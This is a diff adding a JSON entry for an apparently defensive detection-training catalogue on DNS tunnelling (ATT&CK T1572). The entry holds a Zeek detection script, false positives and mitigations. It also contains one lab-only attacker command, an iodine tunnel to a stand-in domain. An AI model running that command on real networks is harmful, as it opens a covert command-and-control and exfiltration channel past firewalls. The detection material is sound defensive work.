@@ -1,0 +1,58 @@
+{
+  "schemaVersion": 1,
+  "id": "T1572",
+  "slug": "dns-tunnelling",
+  "title": "DNS Tunnelling",
+  "category": "network",
+  "difficulty": "intermediate",
+  "orgId": null,
+  "attack": {
+    "tactic": "Command and Control",
+    "tacticId": "TA0011",
+    "attackUrl": "https://attack.mitre.org/techniques/T1572/",
+    "summary": "DNS is allowed almost everywhere, even on locked-down networks. An attacker who controls a domain's authoritative name server can encode data in the subdomain labels of queries (aGVsbG8.tunnel.example.com) and send replies back in TXT or NULL records. The internal resolver forwards everything faithfully, which creates a covert two-way channel for command-and-control or data exfiltration that bypasses egress firewalls.",
+    "representativeCommand": "iodine -f -P <secret> tunnel.example.com",
+    "commandNote": "Illustrative / lab-only. Shown to explain the artifact, not for use against networks you don't own."
+  },
+  "artifact": {
+    "source": "DNS logs (Zeek dns.log / resolver query logs)",
+    "primaryEvent": "Queries with long, high-entropy subdomains and unusual record types",
+    "keyFields": [
+      { "field": "query", "value": "long encoded label (e.g. > 50 chars)", "whyItMatters": "Encoded data makes names far longer and more random-looking than human-chosen hostnames." },
+      { "field": "qtype_name", "value": "TXT / NULL", "whyItMatters": "Tunnels use these record types because they carry arbitrary data back to the client. Normal workstations rarely send many of them." },
+      { "field": "id.orig_h", "value": "<one internal host>", "whyItMatters": "A tunnel shows up as one host sending a steady, high volume of queries to one parent domain." }
+    ],
+    "sampleLogLine": "ts=... id.orig_h=10.0.0.41 query=t7a2kq9vz3mbx0p4wl8n1rdy6fc5hs2gj0e9u4a.tunnel.example.com qtype_name=NULL rcode_name=NOERROR"
+  },
+  "detection": {
+    "format": "zeek",
+    "ruleTitle": "Long DNS Query Names / High TXT-NULL Volume (Heuristic)",
+    "source": "Original (community knowledge)",
+    "rule": "@load base/frameworks/notice\n@load base/protocols/dns\n\nmodule DNSTunnel;\n\nexport {\n    redef enum Notice::Type += { Long_Query_Name, High_TXT_NULL_Volume };\n    const max_query_len = 50 &redef;\n    const txt_null_threshold = 100 &redef;\n}\n\nglobal txt_null_count: table[addr] of count &default=0 &create_expire=5min;\n\nevent dns_request(c: connection, msg: dns_msg, query: string, qtype: count, qclass: count, original_query: string)\n    {\n    if ( |query| > max_query_len )\n        NOTICE([$note=Long_Query_Name, $conn=c,\n                $msg=fmt(\"%s queried a %d-char name: %s\", c$id$orig_h, |query|, query),\n                $identifier=cat(c$id$orig_h)]);\n\n    # 16 = TXT, 10 = NULL\n    if ( qtype == 16 || qtype == 10 )\n        {\n        ++txt_null_count[c$id$orig_h];\n        if ( txt_null_count[c$id$orig_h] == txt_null_threshold )\n            NOTICE([$note=High_TXT_NULL_Volume, $conn=c,\n                    $msg=fmt(\"%s sent %d TXT/NULL queries\", c$id$orig_h, txt_null_threshold),\n                    $identifier=cat(c$id$orig_h)]);\n        }\n    }",
+    "annotations": [
+      { "line": "const max_query_len = 50 &redef;", "explain": "Heuristic: flag query names over 50 characters. Real hostnames are usually shorter, while encoded payloads are long. Tune it with `redef` after checking your own baseline." },
+      { "line": "const txt_null_threshold = 100 &redef;", "explain": "Heuristic: a host sending 100 TXT/NULL queries in the window is far above normal workstation behaviour." },
+      { "line": "&create_expire=5min", "explain": "Each host's counter lasts about 5 minutes, which approximates 'N queries within a short window'." },
+      { "line": "event dns_request(...)", "explain": "Fires for every DNS query Zeek sees, so put the sensor where it can see client→resolver traffic." },
+      { "line": "if ( |query| > max_query_len )", "explain": "Signal 1: abnormally long query names — the encoded data riding in the subdomain." },
+      { "line": "if ( qtype == 16 || qtype == 10 )", "explain": "Signal 2: TXT (16) and NULL (10) queries, which tunnels use to carry data back to the client." },
+      { "line": "$identifier=cat(c$id$orig_h)", "explain": "One notice per host (within the suppression interval), not one per query." }
+    ]
+  },
+  "falsePositives": [
+    "CDNs, cloud services and security products that use long or generated hostnames (some anti-virus reputation lookups encode hashes in DNS).",
+    "SPF, DKIM and DMARC lookups by mail servers (legitimate TXT queries).",
+    "Service-discovery and telemetry agents with long FQDNs."
+  ],
+  "mitigation": {
+    "summary": "Control who can talk DNS to the internet, and watch what they say.",
+    "controls": [
+      "Allow only your internal resolvers to send recursive DNS to the internet; block direct outbound UDP/TCP 53 from clients.",
+      "Inspect DNS query patterns (length, entropy, record type, volume per domain) and alert on tunnelling signatures.",
+      "Use DNS filtering / protective DNS to block known tunnelling domains and newly registered domains."
+    ],
+    "attackDefendRef": "ATT&CK M1037, M1031"
+  },
+  "relatedSlugs": [],
+  "tags": ["dns", "tunnelling", "c2", "exfiltration", "iodine", "txt", "zeek"]
+}
